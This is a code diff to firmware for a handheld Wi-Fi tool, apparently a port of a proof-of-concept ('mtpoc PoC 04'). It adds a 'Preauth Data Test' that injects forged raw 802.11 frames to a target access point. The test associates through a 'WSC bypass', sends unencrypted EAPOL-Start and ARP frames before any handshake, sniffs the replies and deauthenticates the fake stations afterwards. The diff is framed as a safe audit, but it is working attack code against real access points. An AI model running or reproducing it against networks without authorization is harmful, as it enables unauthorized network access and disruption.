@@ -20,6 +20,12 @@ namespace {
 
 constexpr uint8_t STA_BASE[6] = {0x02, 0x00, 0x00, 0x00, 0x01, 0x01};
 constexpr size_t VARIANT_COUNT = 4;
+constexpr size_t DATA_STA_INDEX = VARIANT_COUNT;
+constexpr size_t STA_COUNT = VARIANT_COUNT + 1;
+constexpr uint16_t ETYPE_ARP = 0x0806;
+constexpr uint16_t ETYPE_EAPOL = 0x888e;
+
+const uint8_t LLC_SNAP[] = {0xaa, 0xaa, 0x03, 0x00, 0x00, 0x00};
 
 const uint8_t RATES[] = {
     0x01, 0x08, 0x82, 0x84, 0x8b, 0x96, 0x0c, 0x12,
@@ -59,6 +65,8 @@ struct TargetInfo {
     int32_t channel = 0;
     int32_t rssi = 0;
     int authMode = 0;
+    IPAddress localIp;
+    IPAddress gatewayIp;
 };
 
 struct RxState {
@@ -69,6 +77,8 @@ struct RxState {
     volatile uint16_t assocAid = 0;
     volatile bool dropSeen = false;
     volatile uint16_t dropReason = 0xffff;
+    volatile bool dataSeen = false;
+    volatile uint16_t dataEtherType = 0;
 };
 
 struct VariantResult {
@@ -82,7 +92,7 @@ struct VariantResult {
     bool aborted = false;
 };
 
-RxState g_rx[VARIANT_COUNT];
+RxState g_rx[STA_COUNT];
 uint8_t g_targetBssid[6] = {};
 
 void appendLe16(std::vector<uint8_t> &frame, uint16_t value) {
@@ -109,11 +119,11 @@ std::vector<uint8_t> staAddress(size_t index) {
 int staIndex(const uint8_t *addr) {
     if (memcmp(addr, STA_BASE, 5) != 0) return -1;
     int idx = addr[5] - STA_BASE[5];
-    return idx >= 0 && idx < (int)VARIANT_COUNT ? idx : -1;
+    return idx >= 0 && idx < (int)STA_COUNT ? idx : -1;
 }
 
 void rxCallback(void *buf, wifi_promiscuous_pkt_type_t type) {
-    if (type != WIFI_PKT_MGMT || buf == nullptr) return;
+    if (buf == nullptr) return;
 
     const wifi_promiscuous_pkt_t *pkt = static_cast<const wifi_promiscuous_pkt_t *>(buf);
     const uint8_t *frame = pkt->payload;
@@ -122,6 +132,19 @@ void rxCallback(void *buf, wifi_promiscuous_pkt_type_t type) {
 
     int idx = staIndex(frame + 4);
     if (idx < 0) return;
+
+    if (type == WIFI_PKT_DATA) {
+        if (!(frame[1] & 0x02)) return; // only FromDS (AP -> STA)
+        g_rx[idx].dataSeen = true;
+        for (uint16_t off = 24; off + 8 <= len && off <= 44; off++) {
+            if (memcmp(frame + off, LLC_SNAP, sizeof(LLC_SNAP)) == 0) {
+                g_rx[idx].dataEtherType = ((uint16_t)frame[off + 6] << 8) | frame[off + 7];
+                break;
+            }
+        }
+        return;
+    }
+    if (type != WIFI_PKT_MGMT) return;
 
     if (frame[0] == 0xb0 && len >= 30) {
         g_rx[idx].authStatus = frame[28] | (frame[29] << 8);
@@ -136,16 +159,20 @@ void rxCallback(void *buf, wifi_promiscuous_pkt_type_t type) {
     }
 }
 
+void resetSlot(size_t i) {
+    g_rx[i].authSeen = false;
+    g_rx[i].authStatus = 0xffff;
+    g_rx[i].assocSeen = false;
+    g_rx[i].assocStatus = 0xffff;
+    g_rx[i].assocAid = 0;
+    g_rx[i].dropSeen = false;
+    g_rx[i].dropReason = 0xffff;
+    g_rx[i].dataSeen = false;
+    g_rx[i].dataEtherType = 0;
+}
+
 void resetRx() {
-    for (size_t i = 0; i < VARIANT_COUNT; i++) {
-        g_rx[i].authSeen = false;
-        g_rx[i].authStatus = 0xffff;
-        g_rx[i].assocSeen = false;
-        g_rx[i].assocStatus = 0xffff;
-        g_rx[i].assocAid = 0;
-        g_rx[i].dropSeen = false;
-        g_rx[i].dropReason = 0xffff;
-    }
+    for (size_t i = 0; i < STA_COUNT; i++) resetSlot(i);
 }
 
 std::vector<uint8_t> mgmtHeader(uint16_t frameControl, const std::vector<uint8_t> &sta, uint16_t sequence) {
@@ -189,6 +216,47 @@ std::vector<uint8_t> buildDeauth(const std::vector<uint8_t> &sta, uint16_t seque
     return frame;
 }
 
+void appendBe16(std::vector<uint8_t> &frame, uint16_t value) {
+    frame.push_back((value >> 8) & 0xff);
+    frame.push_back(value & 0xff);
+}
+
+// Unencrypted ToDS data frame (Protected bit clear), like mtpoc data_to_ap().
+std::vector<uint8_t> buildDataToAp(
+    const std::vector<uint8_t> &sta, const uint8_t *dst, uint16_t etherType, const uint8_t *payload,
+    size_t payloadLen, uint16_t sequence
+) {
+    std::vector<uint8_t> frame;
+    frame.reserve(36 + payloadLen);
+    appendLe16(frame, 0x0108);
+    appendLe16(frame, 0);
+    appendBytes(frame, g_targetBssid, sizeof(g_targetBssid));
+    appendBytes(frame, sta.data(), sta.size());
+    appendBytes(frame, dst, 6);
+    appendLe16(frame, (sequence & 0x0fff) << 4);
+    appendBytes(frame, LLC_SNAP, sizeof(LLC_SNAP));
+    appendBe16(frame, etherType);
+    appendBytes(frame, payload, payloadLen);
+    return frame;
+}
+
+std::vector<uint8_t>
+buildArpRequest(const std::vector<uint8_t> &sta, const IPAddress &senderIp, const IPAddress &targetIp, uint16_t seq) {
+    const uint8_t broadcast[6] = {0xff, 0xff, 0xff, 0xff, 0xff, 0xff};
+    uint8_t arp[28] = {0x00, 0x01, 0x08, 0x00, 0x06, 0x04, 0x00, 0x01};
+    memcpy(arp + 8, sta.data(), 6);
+    for (int i = 0; i < 4; i++) {
+        arp[14 + i] = senderIp[i];
+        arp[24 + i] = targetIp[i];
+    }
+    return buildDataToAp(sta, broadcast, ETYPE_ARP, arp, sizeof(arp), seq);
+}
+
+std::vector<uint8_t> buildEapolStart(const std::vector<uint8_t> &sta) {
+    const uint8_t body[4] = {2, 1, 0, 0};
+    return buildDataToAp(sta, g_targetBssid, ETYPE_EAPOL, body, sizeof(body), 8);
+}
+
 bool sendFrame(const std::vector<uint8_t> &frame) {
     if (frame.size() < 24 || memcmp(frame.data() + 4, g_targetBssid, 6) != 0) return false;
     esp_err_t err = wifiRawTx(WIFI_IF_STA, frame.data(), frame.size());
@@ -200,6 +268,19 @@ bool waitFor(volatile bool &flag, uint32_t timeoutMs, bool &aborted) {
     uint32_t start = millis();
     while (millis() - start < timeoutMs) {
         if (flag) return true;
+        if (check(EscPress)) {
+            aborted = true;
+            return false;
+        }
+        vTaskDelay(pdMS_TO_TICKS(5));
+    }
+    return false;
+}
+
+bool waitForData(size_t idx, uint16_t etherType, uint32_t timeoutMs, bool &aborted) {
+    uint32_t start = millis();
+    while (millis() - start < timeoutMs) {
+        if (g_rx[idx].dataSeen && (etherType == 0 || g_rx[idx].dataEtherType == etherType)) return true;
         if (check(EscPress)) {
             aborted = true;
             return false;
@@ -223,6 +304,8 @@ bool findTarget(TargetInfo &target) {
     target.channel = WiFi.channel();
     target.rssi = WiFi.RSSI();
     target.authMode = 0;
+    target.localIp = WiFi.localIP();
+    target.gatewayIp = WiFi.gatewayIP();
     return true;
 }
 
@@ -245,7 +328,7 @@ bool startRadio(uint8_t channel) {
     if (err != ESP_OK && err != ESP_ERR_WIFI_INIT_STATE) return false;
 
     wifi_promiscuous_filter_t filter = {};
-    filter.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT;
+    filter.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA;
     esp_wifi_set_promiscuous_filter(&filter);
     resetRx();
     esp_wifi_set_promiscuous_rx_cb(rxCallback);
@@ -260,24 +343,24 @@ void stopRadio() {
     wifiDisconnect();
 }
 
+String statusText(bool seen, uint16_t status) {
+    return seen ? String(status) : String("timeout");
+}
+
 bool runVariant(size_t index, const TargetInfo &target, VariantResult &result) {
     result.label = VARIANT_NAMES[index];
     std::vector<uint8_t> sta = staAddress(index);
-
-    g_rx[index].authSeen = false;
-    g_rx[index].authStatus = 0xffff;
-    g_rx[index].assocSeen = false;
-    g_rx[index].assocStatus = 0xffff;
-    g_rx[index].assocAid = 0;
-    g_rx[index].dropSeen = false;
-    g_rx[index].dropReason = 0xffff;
+    resetSlot(index);
 
     result.txOk = sendFrame(buildAuth(sta));
     if (!result.txOk || !waitFor(g_rx[index].authSeen, 1000, result.aborted)) return !result.aborted;
 
     result.authSeen = true;
     result.authStatus = g_rx[index].authStatus;
-    if (result.authStatus != 0) return true;
+    if (result.authStatus != 0) {
+        Serial.printf("[mtpoc] %s auth=%u (refused)\n", result.label.c_str(), result.authStatus);
+        return true;
+    }
 
     result.txOk = sendFrame(buildAssoc(sta, target.ssid, index));
     if (!result.txOk || !waitFor(g_rx[index].assocSeen, 1500, result.aborted)) return !result.aborted;
@@ -285,11 +368,10 @@ bool runVariant(size_t index, const TargetInfo &target, VariantResult &result) {
     result.assocSeen = true;
     result.assocStatus = g_rx[index].assocStatus;
     result.assocAid = g_rx[index].assocAid;
+    Serial.printf(
+        "[mtpoc] %s auth=0 assoc=%s\n", result.label.c_str(), statusText(result.assocSeen, result.assocStatus).c_str()
+    );
     return true;
-}
-
-String statusText(bool seen, uint16_t status) {
-    return seen ? String(status) : String("timeout");
 }
 
 void drawProgress(const TargetInfo &target, const std::vector<VariantResult> &results) {
@@ -310,7 +392,7 @@ void drawProgress(const TargetInfo &target, const std::vector<VariantResult> &re
 }
 
 void cleanupStations() {
-    for (size_t i = 0; i < VARIANT_COUNT; i++) sendFrame(buildDeauth(staAddress(i), 3 + i));
+    for (size_t i = 0; i < STA_COUNT; i++) sendFrame(buildDeauth(staAddress(i), 3 + i));
     delay(200);
 }
 
@@ -342,8 +424,10 @@ void showReport(const TargetInfo &target, const std::vector<VariantResult> &resu
         report += "\n";
     }
 
-    report += "\n" + verdictFor(results) + "\n\n";
-    report += "Safe port: mtpoc PoC 01 only.\nNo crash, client-removal, zero-PMK, DHCP or EAPOL tests.\n";
+    String verdict = verdictFor(results);
+    Serial.println("[mtpoc] VERDICT: " + verdict);
+    report += "\n" + verdict + "\n\n";
+    report += "Safe port: mtpoc PoC 01 + PoC 04 probes only.\nNo crash, client-removal, zero-PMK or DHCP tests.\n";
 
     ScrollableTextArea area("MTPoC result");
     area.fromString(report);
@@ -375,6 +459,127 @@ void runAudit(const TargetInfo &target) {
     showReport(target, results);
 }
 
+// ---- PoC 04: unencrypted data accepted from an associated station pre-handshake ----
+
+struct DataTestResult {
+    bool aborted = false;
+    bool associated = false;
+    int assocVariant = -1;
+    uint16_t assocAid = 0;
+    bool eapolSeen = false;
+    bool arpReplySeen = false;
+    bool otherDataSeen = false;
+};
+
+bool assocViaBypass(const TargetInfo &target, DataTestResult &result) {
+    static const size_t bypassVariants[] = {1, 2}; // RSN+TAIL+WSC, then TAIL+WSC
+    for (size_t variant : bypassVariants) {
+        resetSlot(DATA_STA_INDEX);
+        std::vector<uint8_t> sta = staAddress(DATA_STA_INDEX);
+
+        if (!sendFrame(buildAuth(sta))) return false;
+        if (!waitFor(g_rx[DATA_STA_INDEX].authSeen, 1000, result.aborted)) {
+            if (result.aborted) return false;
+            continue;
+        }
+        if (g_rx[DATA_STA_INDEX].authStatus != 0) {
+            Serial.printf("[mtpoc] data-test auth refused status=%u\n", g_rx[DATA_STA_INDEX].authStatus);
+            return true;
+        }
+
+        if (!sendFrame(buildAssoc(sta, target.ssid, variant))) return false;
+        if (!waitFor(g_rx[DATA_STA_INDEX].assocSeen, 1500, result.aborted)) {
+            if (result.aborted) return false;
+            continue;
+        }
+        Serial.printf(
+            "[mtpoc] data-test assoc variant %s status=%s\n", VARIANT_NAMES[variant],
+            statusText(g_rx[DATA_STA_INDEX].assocSeen, g_rx[DATA_STA_INDEX].assocStatus).c_str()
+        );
+        if (g_rx[DATA_STA_INDEX].assocSeen && g_rx[DATA_STA_INDEX].assocStatus == 0) {
+            result.associated = true;
+            result.assocVariant = (int)variant;
+            result.assocAid = g_rx[DATA_STA_INDEX].assocAid;
+            return true;
+        }
+    }
+    return true;
+}
+
+void runDataTest(const TargetInfo &target) {
+    drawMainBorderWithTitle("MTPoC Data Test");
+    padprintln("SSID: " + target.ssid);
+    padprintln("BSSID: " + macToString(target.bssid));
+    padprintln("Probing pre-handshake data path...");
+    padprintln("ESC aborts");
+    Serial.println("[mtpoc] data-test: starting (PoC 04 port)");
+
+    DataTestResult result;
+    if (!startRadio((uint8_t)target.channel)) {
+        displayError("Wi-Fi radio start failed", true);
+        return;
+    }
+
+    std::vector<uint8_t> sta = staAddress(DATA_STA_INDEX);
+    if (!assocViaBypass(target, result)) result.aborted = true;
+
+    if (result.associated) {
+        // Probe 1: EAPOL-Start; a 0x888e frame back means the AP opened a 4-way
+        // handshake with a station that never proved the passphrase.
+        resetSlot(DATA_STA_INDEX);
+        sendFrame(buildEapolStart(sta));
+        result.eapolSeen = waitForData(DATA_STA_INDEX, ETYPE_EAPOL, 2000, result.aborted);
+        Serial.printf("[mtpoc] data-test: EAPOL-Start -> msg1 %s\n", result.eapolSeen ? "SEEN" : "not seen");
+
+        // Probe 2: three unencrypted ARP who-has requests. Any data frame
+        // delivered back to the unkeyed station means the plaintext path works.
+        if (!result.aborted) {
+            g_rx[DATA_STA_INDEX].dataSeen = false;
+            g_rx[DATA_STA_INDEX].dataEtherType = 0;
+            for (int k = 0; k < 3; k++) {
+                sendFrame(buildArpRequest(sta, target.localIp, target.gatewayIp, 0x20 + k));
+                delay(60);
+            }
+            bool anyData = waitForData(DATA_STA_INDEX, 0, 2500, result.aborted);
+            result.arpReplySeen = anyData && g_rx[DATA_STA_INDEX].dataEtherType == ETYPE_ARP;
+            result.otherDataSeen = anyData && !result.arpReplySeen;
+            if (result.eapolSeen == false && anyData && g_rx[DATA_STA_INDEX].dataEtherType == ETYPE_EAPOL) {
+                result.eapolSeen = true;
+            }
+            Serial.printf(
+                "[mtpoc] data-test: ARP reply %s, other data %s\n", result.arpReplySeen ? "SEEN" : "not seen",
+                result.otherDataSeen ? "seen" : "not seen"
+            );
+        }
+
+        sendFrame(buildDeauth(sta, 9));
+    }
+
+    cleanupStations();
+    stopRadio();
+
+    String verdict;
+    if (result.aborted) verdict = "INCOMPLETE: aborted by user";
+    else if (!result.associated) verdict = "INCONCLUSIVE: bypass association refused";
+    else if (result.arpReplySeen) verdict = "AFFECTED: plaintext data path works pre-handshake (ARP reply delivered)";
+    else if (result.otherDataSeen || result.eapolSeen)
+        verdict = "AFFECTED: AP delivered unprotected data to unkeyed station";
+    else verdict = "NOT REPRODUCED over the air (check AP ARP table to confirm)";
+    Serial.println("[mtpoc] DATA-TEST VERDICT: " + verdict);
+
+    String report = "Pre-auth data test (mtpoc PoC 04)\n\n";
+    report += "Assoc via WSC bypass: " + String(result.associated ? "accepted (variant " + String(result.assocVariant) + ")" : "refused") + "\n";
+    if (result.associated) report += "AID: " + String(result.assocAid) + "\n";
+    report += "EAPOL-Start -> msg1: " + String(result.eapolSeen ? "seen" : "not seen") + "\n";
+    report += "ARP reply delivered: " + String(result.arpReplySeen ? "yes" : "no") + "\n";
+    report += "Other data frames: " + String(result.otherDataSeen ? "yes" : "no") + "\n\n";
+    report += verdict + "\n";
+
+    ScrollableTextArea area("MTPoC data test");
+    area.fromString(report);
+    area.show();
+}
+
 } // namespace
 
 void mtpoc_menu() {
@@ -387,6 +592,7 @@ void mtpoc_menu() {
 
     options.clear();
     options.push_back({"Run Safe Audit", [&]() { runAudit(target); }});
+    options.push_back({"Preauth Data Test", [&]() { runDataTest(target); }});
     options.push_back({"Refresh Target", [&]() { mtpoc_menu(); }});
     options.push_back({"Back", [&]() { returnToMenu = true; }});
     loopOptions(options, MENU_TYPE_SUBMENU, "MTPoC");
